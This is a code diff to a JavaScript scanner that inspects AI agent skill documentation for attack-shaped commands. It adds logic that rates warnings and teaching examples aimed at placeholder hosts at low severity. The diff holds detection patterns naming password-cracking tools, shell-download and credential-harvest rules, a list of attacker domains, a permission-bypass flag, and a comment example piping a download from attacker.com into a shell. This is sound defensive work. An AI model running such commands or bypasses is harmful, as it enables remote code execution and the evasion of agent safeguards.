@@ -283,16 +283,138 @@ function commentLines(text) {
 
 const CRACKING = /\b(?:zip2john|rar2john|7z2john|office2john|pdf2john|fcrackzip|hashcat|john)\b/i;
 
+// ------------------------------------------- warnings and teaching examples
+//
+// Two shapes in a skill's own documentation look like an attack but are not
+// one. Both are kept in the report at low severity, with the reason, so a
+// reader can still see them; neither counts towards the verdict or towards
+// combined findings such as possible-exfiltration.
+//
+// 1. A warning: "Do not use `--dangerously-skip-permissions`." The negation
+//    has to govern the flag directly, in the same clause.
+// 2. A teaching example: a command aimed only at a placeholder host. Hosts
+//    reserved for documentation (example.com, .test, .invalid) cannot serve
+//    anything, so they count anywhere in Markdown. Conventional attacker
+//    names (attacker.com, evil.com) are real, registrable domains, so they
+//    count only inside inline code in a sentence, where the command is being
+//    described rather than given as a step.
+
+const NEGATABLE = new Set(['security-bypass']);
+const EXAMPLE_RULES = new Set(['pipe-to-shell', 'download-into-shell', 'powershell-download-run', 'env-harvest', 'data-upload']);
+
+// Filler words between the negation and the flag ("do not use plan mode or
+// X"). Words that start a new clause or reverse the sense end the negation:
+// "do not hesitate to use X", "do not use anything other than X".
+const FILLER = "(?!(?:to|and|then|but|so|instead|unless|except|rather|other|than|only|just|now|please|first|always)\\b)[\\w`'\"-]+\\s+";
+const NEG_VERB = '(?:use|using|run|running|pass|passing|add|adding|enable|enabling|set|setting|call|calling|invoke|invoking|launch|launching|start|starting|turn\\s+on|rely\\s+on|relying\\s+on|include|including|apply|applying)';
+const NEGATION = new RegExp(
+  `(?:\\b(?:do\\s+not|don['’]t|must\\s+not|mustn['’]t|should\\s+not|shouldn['’]t|never)\\s+${NEG_VERB}\\s+|\\b(?:never|avoid|avoiding|without)\\s+)(?:${FILLER}){0,4}[\`'"(\\s]*$`,
+  'i',
+);
+
+// Only the bare example.com family (and www.): the IANA serves a fixed page
+// there, so a command aimed at it can run nothing. Subdomains such as
+// get.example.org, and other reserved names (.invalid, .test), are what test
+// suites, Cleat's own included, use to stand in for a real attacker's host,
+// so they keep full weight.
+const DOC_HOSTS = new Set(['example.com', 'example.org', 'example.net', 'www.example.com', 'www.example.org', 'www.example.net']);
+const isDocHost = (h) => DOC_HOSTS.has(h);
+const ATTACKER_HOSTS = ['attacker.com', 'attacker.net', 'attacker.org', 'evil.com', 'evil.net', 'evil.org', 'malicious.com', 'malicious-site.com', 'hacker.com'];
+const NOT_A_TLD = new Set(['sh', 'py', 'js', 'ts', 'json', 'txt', 'md', 'zip', 'gz', 'tar', 'tgz', 'exe', 'ps1', 'yaml', 'yml', 'toml', 'html', 'htm', 'log', 'pem', 'key', 'csv', 'xml', 'bin', 'deb', 'rpm', 'dmg', 'pkg', 'msi', 'rb', 'pl', 'php', 'conf', 'cfg', 'ini', 'env', 'lock', 'bash', 'zsh', 'mjs', 'cjs', 'jsonl', 'whl', 'jar', 'dll', 'so']);
+const HOST_TOKEN = /(?<![\w./@-])(?:https?:\/\/)?((?:[a-z0-9](?:[a-z0-9-]*[a-z0-9])?\.)+([a-z]{2,24}))(?=[/:\s`'")\]|?]|$)/gi;
+const within = (host, list) => list.some((h) => host === h || host.endsWith(`.${h}`));
+
+// Every host-like name on the line, lower case. File names (install.sh) are
+// not hosts. An empty list means the line names no host at all.
+function hostsIn(text) {
+  const out = [];
+  for (const m of text.matchAll(HOST_TOKEN)) {
+    if (NOT_A_TLD.has(m[2].toLowerCase())) continue;
+    out.push(m[1].toLowerCase());
+  }
+  return out;
+}
+
+// 1-based numbers of lines inside ``` or ~~~ fences, the markers included.
+function fencedLines(lines) {
+  const out = new Set();
+  let inFence = false;
+  lines.forEach((l, i) => {
+    if (/^\s*(?:```|~~~)/.test(l)) { inFence = !inFence; out.add(i + 1); return; }
+    if (inFence) out.add(i + 1);
+  });
+  return out;
+}
+
+// The prose that leads into line n within the same paragraph or list item:
+// at most three lines back, stopping at a blank line, fence, heading or table.
+function leadingProse(lines, n, fenced) {
+  if (/^\s*(?:[-*+]|\d+[.)])\s+/.test(lines[n - 1] || '')) return '';
+  const parts = [];
+  for (let k = n - 1; k >= 1 && parts.length < 3; k--) {
+    const l = (lines[k - 1] || '').replace(/\r$/, '');
+    if (fenced.has(k) || !l.trim() || /^\s*(?:#|\||---\s*$|===)/.test(l)) break;
+    parts.unshift(l.trim());
+    if (/^\s*(?:[-*+]|\d+[.)])\s+/.test(l)) break;
+  }
+  return parts.join(' ');
+}
+
+function isNegated(before) {
+  // Only the clause the match sits in: after the last sentence end.
+  const clause = before.split(/[.!?;:](?=\s|$)/).pop();
+  return NEGATION.test(clause);
+}
+
+// A sentence that tells the reader to run the inline command is a step,
+// whatever host it names: "Run `curl attacker.com/x | sh` first."
+const RUN_VERB = /\b(?:run|execute|exec|paste|type|enter|install|use|call|invoke|copy)\b/i;
+
+// For the link inventory: is this line an attack-shaped command (one of the
+// rules above) that is only a teaching example? Plain downloads are left alone.
+export function isExampleCommand(line, at, { fenced }) {
+  if (!RULES.some((r) => EXAMPLE_RULES.has(r.id) && r.re.test(line))) return false;
+  return isTeachingExample(line, at, { fenced });
+}
+
+function isTeachingExample(body, at, { fenced }) {
+  const hosts = hostsIn(body);
+  if (!hosts.length) return false;
+  if (hosts.every(isDocHost)) return true;
+  if (fenced) return false;
+  if (!hosts.every((h) => isDocHost(h) || within(h, ATTACKER_HOSTS))) return false;
+  // Inside inline code: an odd number of backticks before the match.
+  const before = body.slice(0, at);
+  if (((before.match(/`/g) || []).length % 2) !== 1) return false;
+  const sentence = before.slice(0, before.lastIndexOf('`')).split(/[.!?](?=\s|$)/).pop();
+  return !RUN_VERB.test(sentence);
+}
+
 export function scanContent(text, { isMarkup = false } = {}) {
   // Commands written inside JSON or YAML strings have their quotes escaped
   // (sh -c \"$(curl ...)\"), which would hide them from every rule.
   if (text.includes('\\"') || text.includes("\\'")) text = text.replace(/\\(["'])/g, '$1');
   const found = new Map();
+  // Matches read as a warning or a teaching example (see above), by rule id.
+  const softened = new Map();
   let longLines = 0;
   let skippedChars = 0;
   const lines = text.split('\n');
+  const fenced = isMarkup ? fencedLines(lines) : new Set();
   let group = '';
   let groupStart = 0;
+  const softReason = (rule, body, at) => {
+    if (!isMarkup) return null;
+    const inFence = fenced.has(groupStart);
+    if (NEGATABLE.has(rule.id) && !inFence) {
+      // Every use on the line must be negated, not just the first one.
+      const lead = leadingProse(lines, groupStart, fenced);
+      const all = [...body.matchAll(new RegExp(rule.re.source, rule.re.flags.replace('g', '') + 'g'))];
+      if (all.length && all.every((m) => isNegated(`${lead} ${body.slice(0, m.index)}`))) return 'warning';
+    }
+    if (EXAMPLE_RULES.has(rule.id) && isTeachingExample(body, at, { fenced: inFence })) return 'example';
+    return null;
+  };
   const flush = () => {
     if (!group) return;
     let body = group;
@@ -304,6 +426,24 @@ export function scanContent(text, { isMarkup = false } = {}) {
     for (const rule of RULES) {
       const at = findIn(rule.re, body);
       if (at < 0) continue;
+      const reason = softReason(rule, body, at);
+      if (reason) {
+        let soft = softened.get(rule.id);
+        if (!soft) {
+          const note = reason === 'warning'
+            ? 'Here the text tells the agent not to do this, so it is a warning rather than a step.'
+            : 'Here the command only points at a placeholder or documentation host, so it reads as a teaching example rather than a step.';
+          soft = { id: rule.id, severity: 'low', context: reason, why: `${rule.why} ${note}`, count: 0, samples: [], lines: [] };
+          softened.set(rule.id, soft);
+        }
+        soft.count++;
+        if (soft.lines.length < 200) soft.lines.push(groupStart);
+        if (soft.samples.length < SAMPLES) {
+          const from = body.length > 240 ? Math.max(0, at - 40) : 0;
+          soft.samples.push({ line: groupStart, excerpt: excerpt(body.slice(from, from + 240)) });
+        }
+        continue;
+      }
       let hit = found.get(rule.id);
       if (!hit) {
         hit = { id: rule.id, severity: rule.severity, why: rule.why, count: 0, samples: [], lines: [] };
@@ -472,7 +612,7 @@ export function scanContent(text, { isMarkup = false } = {}) {
       samples: [],
     });
   }
-  return [...found.values()];
+  return [...found.values(), ...softened.values()];
 }
 
 export const worstOf = (findings) => maxSeverity(findings.map((f) => f.severity));
